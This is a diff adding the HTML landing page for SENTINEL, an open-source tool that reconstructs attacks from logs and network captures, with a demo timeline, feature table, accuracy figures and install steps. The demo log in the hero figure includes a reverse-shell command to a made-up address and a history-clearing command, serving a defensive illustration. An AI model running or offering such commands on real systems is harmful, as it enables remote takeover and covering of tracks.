@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SENTINEL: see how an attack happened</title>
+<meta name="description" content="SENTINEL finds attacks in logs and network traffic and joins them into one story. Free and open source, in your browser or on your computer.">
+<meta property="og:title" content="SENTINEL: see how an attack happened">
+<meta property="og:description" content="Finds attacks in logs and network traffic and joins them into one story. Free and open source.">
+<meta property="og:image" content="https://mabddev.github.io/sentinel/images/attack-story.png">
+<link rel="icon" href="images/logo.png">
+<link rel="stylesheet" href="style.css">
+<link rel="stylesheet" href="home.css">
+</head>
+<body>
+<header class="top wrap">
+  <a class="brand" href="./"><img src="images/logo.png" alt="" width="36" height="36">SENTINEL</a>
+  <nav>
+    <a href="#versions">Browser or desktop</a>
+    <a href="#accuracy">Accuracy</a>
+    <a href="https://github.com/mabddev/sentinel">GitHub</a>
+  </nav>
+</header>
+
+<main>
+<section class="hero wrap">
+  <div class="pitch">
+    <h1>Your logs know how they got in.</h1>
+    <p>SENTINEL reads logs and network captures, finds the attack in them, and puts it in order: first scan to last step, each tied to its evidence.</p>
+    <p class="actions">
+      <a class="button main" href="app/">Open the web app</a>
+      <a class="button" href="#install">Install on your computer</a>
+    </p>
+    <p class="note">The web app needs no account, and your files stay on your computer.</p>
+  </div>
+  <figure class="change">
+    <div class="raw" aria-label="Lines from a server log">
+<pre><span>09:00:00 Accepted publickey for alice from 10.0.0.5</span>
+<mark>09:01:36 Failed password for root from 203.0.113.66</mark>
+<mark>09:02:50 Accepted password for root from 203.0.113.66</mark>
+<span>09:05:00 Failed password for invalid user admin</span>
+<mark>09:08:25 add 'support2' to group 'sudo'</mark>
+<mark>09:08:40 root ran: bash -i >&amp; /dev/tcp/203.0.113.66</mark>
+<mark>09:09:00 root ran: history -c</mark></pre>
+    </div>
+    <ol class="steps">
+      <li class="high"><span class="what">25 wrong passwords from one address</span><span class="when">Guessing passwords, 09:01</span></li>
+      <li class="critical"><span class="what">Login as root after 25 failures</span><span class="when">Getting in, 1 minute later</span></li>
+      <li class="high"><span class="what">support2 made an administrator</span><span class="when">Gaining rights, 5 minutes later</span></li>
+      <li class="critical"><span class="what">Reverse shell to the attacker</span><span class="when">Running commands, 15 seconds later</span></li>
+      <li class="medium"><span class="what">Shell history erased</span><span class="when">Hiding, 20 seconds later</span></li>
+    </ol>
+    <figcaption>From the built-in demo. The addresses are made up.</figcaption>
+  </figure>
+</section>
+
+<section class="wrap reads">
+  <h2>What it reads, and what it finds</h2>
+  <dl>
+    <div><dt>Windows event logs</dt><dd>Password theft, stolen administrator rights, code injection, hidden autostart entries, and attackers moving between computers.</dd></div>
+    <div><dt>Linux and web server logs</dt><dd>Password guessing, logins after many failures, SQL injection, Log4Shell, scanners, and reverse shells.</dd></div>
+    <div><dt>Network captures</dt><dd>Port scans, malware that calls home, data hidden in DNS, and passwords sent in the clear.</dd></div>
+  </dl>
+  <p>Findings name the matching <a href="https://attack.mitre.org/">MITRE ATT&amp;CK</a> technique. SENTINEL has 39 rules of its own and can add over 1,000 from the <a href="https://github.com/SigmaHQ/sigma">Sigma</a> project.</p>
+</section>
+
+<section id="versions" class="band">
+  <div class="wrap">
+    <h2>In your browser, or complete on your computer</h2>
+    <div class="scroll"><table>
+      <thead><tr><th></th><th scope="col">Web app</th><th scope="col">Desktop app</th></tr></thead>
+      <tbody>
+        <tr><th scope="row">Logs and captures, findings, attack story, reports</th><td>Yes</td><td>Yes</td></tr>
+        <tr><th scope="row">Works without internet</th><td>Once the page is open</td><td>Yes</td></tr>
+        <tr><th scope="row">Keeps your work</th><td>Until you close the tab</td><td>Yes</td></tr>
+        <tr><th scope="row">Watches this computer live</th><td>No</td><td>Yes</td></tr>
+        <tr><th scope="row">Threat lists, Tor relays, and online lookups</th><td>No</td><td>Yes</td></tr>
+        <tr><th scope="row">AI assistant, and 25 tools such as Nmap and YARA</th><td>No</td><td>Yes</td></tr>
+        <tr><th scope="row">Large files</th><td>Slower</td><td>Best</td></tr>
+      </tbody>
+    </table></div>
+    <p>The web app runs the same scanner as the desktop app, inside your browser. The page is not allowed to send data to any other site.</p>
+    <p><a class="button main" href="app/">Open the web app</a></p>
+  </div>
+</section>
+
+<section id="accuracy" class="wrap">
+  <h2>How much does it catch?</h2>
+  <p>Tested on 121 public recordings of real attack techniques, kept aside while the rules were written.</p>
+  <div class="bars" role="img" aria-label="Recordings flagged: 60 percent with SENTINEL's own rules, 72 percent with Sigma rules added">
+    <div><span>Own rules</span><i style="--share:60%"></i><b>60%</b></div>
+    <div><span>With Sigma rules</span><i style="--share:72%"></i><b>72%</b></div>
+  </div>
+  <p>On three clean Windows computers, its own rules raised 10 serious alerts in 174,196 events. Most pointed to real changes, such as a cleared log. The <a href="https://github.com/mabddev/sentinel#how-well-does-it-detect">README</a> explains how this was measured. A finding is a lead to check, not proof.</p>
+</section>
+
+<section class="wrap look">
+  <h2>The desktop app</h2>
+  <img src="images/detections.png" width="1140" height="740" loading="lazy" alt="Detections page listing the attacks found in the demo evidence, with the details of a reverse shell">
+</section>
+
+<section id="install" class="wrap">
+  <h2>Install on your computer</h2>
+  <p>You need <a href="https://www.python.org/downloads/">Python 3.10 or newer</a> and <a href="https://git-scm.com/downloads">Git</a>. It works on Windows, Linux, and macOS, without administrator rights.</p>
+<pre class="code">git clone https://github.com/mabddev/sentinel.git
+cd sentinel</pre>
+  <ul>
+    <li><strong>Windows:</strong> double-click <code>install.bat</code>. SENTINEL then appears in the Start menu.</li>
+    <li><strong>Linux and macOS:</strong> run <code>./install.sh</code>.</li>
+  </ul>
+</section>
+</main>
+
+<footer class="wrap">
+  <p>Free under the MIT License. <a href="https://github.com/mabddev/sentinel">Source code</a> · <a href="https://github.com/mabddev/sentinel/issues">Report a problem</a></p>
+</footer>
+</body>
+</html>
